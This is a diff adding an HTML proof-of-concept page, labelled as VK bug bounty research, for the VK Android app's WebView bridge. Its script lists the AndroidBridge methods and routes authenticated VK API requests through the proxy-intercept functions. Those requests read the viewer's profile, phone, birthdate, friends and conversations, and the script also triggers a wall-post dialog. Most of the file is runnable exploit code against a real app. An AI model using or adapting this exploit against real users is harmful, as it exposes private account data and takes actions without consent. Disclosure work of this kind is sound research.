@@ -1,0 +1,349 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>VK Community App Proxy Bridge PoC</title>
+<style>
+  :root {
+    --bg: #0f1115;
+    --text: #e6e9ef;
+    --ok: #7ee2a3;
+    --err: #ff8a8a;
+    --border: #2a2d35;
+    --card-bg: #181b21;
+    --accent: #5b8def;
+  }
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+    padding: 16px;
+    line-height: 1.5;
+    min-height: 100vh;
+  }
+  h1 {
+    font-size: 1.25rem;
+    text-align: center;
+    padding: 14px 16px;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    background: var(--card-bg);
+    margin-bottom: 12px;
+  }
+  .banner {
+    text-align: center;
+    padding: 10px 16px;
+    border-radius: 8px;
+    background: #1a2332;
+    border: 1px solid var(--accent);
+    color: var(--accent);
+    font-weight: 600;
+    font-size: 0.95rem;
+    margin-bottom: 16px;
+  }
+  .info {
+    font-size: 0.85rem;
+    color: #8b8fa3;
+    text-align: center;
+    margin-bottom: 16px;
+  }
+  #log {
+    background: var(--card-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 12px;
+    font-family: 'Cascadia Code', 'Fira Code', monospace;
+    font-size: 0.82rem;
+    white-space: pre-wrap;
+    word-break: break-all;
+    max-height: 200px;
+    overflow-y: auto;
+    margin-bottom: 16px;
+  }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin-bottom: 16px;
+  }
+  th, td {
+    text-align: left;
+    padding: 10px 12px;
+    border-bottom: 1px solid var(--border);
+    font-size: 0.88rem;
+  }
+  th {
+    background: var(--card-bg);
+    color: #8b8fa3;
+    font-weight: 600;
+    text-transform: uppercase;
+    font-size: 0.75rem;
+    letter-spacing: 0.5px;
+  }
+  td.ok { color: var(--ok); }
+  td.err { color: var(--err); }
+  .resp-cell {
+    max-width: 0;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+  }
+  .resp-cell.expanded {
+    white-space: pre-wrap;
+    word-break: break-all;
+    max-width: none;
+  }
+  .resp-cell { cursor: pointer; }
+  .tag {
+    display: inline-block;
+    padding: 2px 8px;
+    border-radius: 4px;
+    font-size: 0.78rem;
+    font-weight: 600;
+  }
+  .tag-ok { background: rgba(126,226,163,0.15); color: var(--ok); }
+  .tag-err { background: rgba(255,138,138,0.15); color: var(--err); }
+  .tag-wait { background: rgba(91,141,239,0.15); color: var(--accent); }
+  button {
+    display: block;
+    margin: 0 auto 16px;
+    padding: 10px 28px;
+    border: none;
+    border-radius: 8px;
+    background: var(--accent);
+    color: #fff;
+    font-size: 0.95rem;
+    font-weight: 600;
+    cursor: pointer;
+  }
+  button:hover { opacity: 0.85; }
+  button:disabled { opacity: 0.4; cursor: default; }
+  footer {
+    text-align: center;
+    color: #555;
+    font-size: 0.75rem;
+    padding-top: 12px;
+    border-top: 1px solid var(--border);
+  }
+</style>
+</head>
+<body>
+
+<h1>Authorized security research &mdash; Community App Proxy Bridge Test</h1>
+<div class="banner">READ-ONLY. No data sent externally.</div>
+<div class="info">
+  VK Bug Bounty &mdash; WebViewFragment authenticated proxy bridge (AndroidBridge) PoC<br>
+  Tests shouldInterceptRequest via _VK_PROXY_REQUEST_ marker
+</div>
+
+<div id="log"></div>
+
+<table>
+  <thead>
+    <tr>
+      <th>#</th>
+      <th>API Method</th>
+      <th>Status</th>
+      <th>Response (click to expand)</th>
+    </tr>
+  </thead>
+  <tbody id="results"></tbody>
+</table>
+
+<button id="runBtn" onclick="runTests()">Run Proxy Bridge Tests</button>
+
+<footer>VK Bug Bounty &mdash; Authorized Red-Team Research &mdash; Proxy Bridge PoC</footer>
+
+<script>
+var logEl = document.getElementById('log');
+var resultsEl = document.getElementById('results');
+var reqCounter = 0;
+
+function log(msg) {
+  var ts = new Date().toISOString().slice(11, 23);
+  logEl.textContent += '[' + ts + '] ' + msg + '\n';
+  logEl.scrollTop = logEl.scrollHeight;
+}
+
+function addRow(idx, method, status, response) {
+  var tr = document.createElement('tr');
+  var isOk = status === 'OK';
+  tr.innerHTML =
+    '<td>' + idx + '</td>' +
+    '<td>' + method + '</td>' +
+    '<td><span class="tag ' + (isOk ? 'tag-ok' : 'tag-err') + '">' + status + '</span></td>' +
+    '<td class="resp-cell ' + (isOk ? 'ok' : 'err') + '">' + escapeHtml(response) + '</td>';
+  tr.querySelector('.resp-cell').addEventListener('click', function() {
+    this.classList.toggle('expanded');
+  });
+  resultsEl.appendChild(tr);
+}
+
+function updateRow(idx, status, response) {
+  var rows = resultsEl.querySelectorAll('tr');
+  for (var i = 0; i < rows.length; i++) {
+    if (rows[i].children[0].textContent == String(idx)) {
+      var isOk = status === 'OK';
+      rows[i].children[2].innerHTML = '<span class="tag ' + (isOk ? 'tag-ok' : 'tag-err') + '">' + status + '</span>';
+      var cell = rows[i].children[3];
+      cell.className = 'resp-cell ' + (isOk ? 'ok' : 'err');
+      cell.textContent = response;
+      return;
+    }
+  }
+}
+
+function escapeHtml(str) {
+  var d = document.createElement('div');
+  d.textContent = str;
+  return d.innerHTML;
+}
+
+function hasBridge() {
+  return typeof window.AndroidBridge !== 'undefined';
+}
+
+function registerProxyRequest(reqId) {
+  try {
+    if (hasBridge() && typeof window.AndroidBridge.onWebAppProxyAddAwaitRequest === 'function') {
+      window.AndroidBridge.onWebAppProxyAddAwaitRequest(reqId);
+      log('onWebAppProxyAddAwaitRequest("' + reqId + '") -> called');
+      return true;
+    } else {
+      log('onWebAppProxyAddAwaitRequest not available');
+      return false;
+    }
+  } catch (e) {
+    log('onWebAppProxyAddAwaitRequest error: ' + e.message);
+    return false;
+  }
+}
+
+function interceptRequest(reqId, contentType, dataUri) {
+  try {
+    if (hasBridge() && typeof window.AndroidBridge.onWebAppProxyInterceptAsyncRequest === 'function') {
+      window.AndroidBridge.onWebAppProxyInterceptAsyncRequest(reqId, contentType, dataUri);
+      log('onWebAppProxyInterceptAsyncRequest("' + reqId + '") -> called');
+      return true;
+    } else {
+      log('onWebAppProxyInterceptAsyncRequest not available');
+      return false;
+    }
+  } catch (e) {
+    log('onWebAppProxyInterceptAsyncRequest error: ' + e.message);
+    return false;
+  }
+}
+
+function proxyXhr(method, params, rowIdx) {
+  return new Promise(function(resolve) {
+    reqCounter++;
+    var reqId = 'req' + reqCounter;
+    var body = 'v=5.199';
+    if (params) body += '&' + params;
+
+    log('--- Test ' + rowIdx + ': ' + method + ' ---');
+
+    var registered = registerProxyRequest(reqId);
+    var intercepted = interceptRequest(
+      reqId,
+      'application/x-www-form-urlencoded',
+      'data:;base64,' + btoa(body)
+    );
+
+    var url = 'https://api.vk.com/method/' + method + '_VK_PROXY_REQUEST_' + reqId;
+    log('XHR -> ' + url);
+
+    var xhr = new XMLHttpRequest();
+    xhr.open('GET', url, true);
+    xhr.timeout = 10000;
+
+    xhr.onload = function() {
+      var text = xhr.responseText || '(empty)';
+      log(method + ' response (' + xhr.status + '): ' + text.substring(0, 200));
+      if (xhr.status >= 200 && xhr.status < 400) {
+        updateRow(rowIdx, 'OK', text);
+        resolve({ status: 'OK', data: text });
+      } else {
+        updateRow(rowIdx, 'HTTP ' + xhr.status, text);
+        resolve({ status: 'HTTP ' + xhr.status, data: text });
+      }
+    };
+
+    xhr.onerror = function() {
+      var msg = 'Network error (bridge may not be active)';
+      log(method + ' error: ' + msg);
+      updateRow(rowIdx, 'ERROR', msg);
+      resolve({ status: 'ERROR', data: msg });
+    };
+
+    xhr.ontimeout = function() {
+      var msg = 'Timeout (10s)';
+      log(method + ' timeout');
+      updateRow(rowIdx, 'TIMEOUT', msg);
+      resolve({ status: 'TIMEOUT', data: msg });
+    };
+
+    xhr.send();
+  });
+}
+
+function testCallMethod() {
+  log('--- Test: callMethod showWallPostBox ---');
+  try {
+    if (hasBridge() && window.AndroidBridge.callMethod) {
+      window.AndroidBridge.callMethod('showWallPostBox', '{"text":"PROXY_BRIDGE_TEST"}');
+      log('callMethod("showWallPostBox") -> called');
+      return 'Called (check UI)';
+    } else {
+      log('callMethod not available on bridge');
+      return 'Not available';
+    }
+  } catch (e) {
+    log('callMethod error: ' + e.message);
+    return 'Error: ' + e.message;
+  }
+}
+
+async function runTests() {
+  var btn = document.getElementById('runBtn');
+  btn.disabled = true;
+  btn.textContent = 'Running...';
+  resultsEl.innerHTML = '';
+  logEl.textContent = '';
+
+  log('AndroidBridge present: ' + hasBridge());
+  if (hasBridge()) {
+    var methods = Object.getOwnPropertyNames(window.AndroidBridge);
+    log('Bridge methods: ' + methods.join(', '));
+  }
+
+  var tests = [
+    { method: 'account.getProfileInfo', params: '' },
+    { method: 'users.get', params: 'fields=bdate,phone,city' },
+    { method: 'friends.get', params: 'count=3' },
+    { method: 'messages.getConversations', params: 'count=1' }
+  ];
+
+  for (var i = 0; i < tests.length; i++) {
+    addRow(i + 1, tests[i].method, 'WAIT', 'Pending...');
+  }
+  addRow(tests.length + 1, 'callMethod(showWallPostBox)', 'WAIT', 'Pending...');
+
+  for (var i = 0; i < tests.length; i++) {
+    await proxyXhr(tests[i].method, tests[i].params, i + 1);
+  }
+
+  var callResult = testCallMethod();
+  var callOk = callResult.indexOf('Called') === 0;
+  updateRow(tests.length + 1, callOk ? 'OK' : 'N/A', callResult);
+
+  log('=== All tests complete ===');
+  btn.textContent = 'Run Again';
+  btn.disabled = false;
+}
+</script>
+
+</body>
+</html>
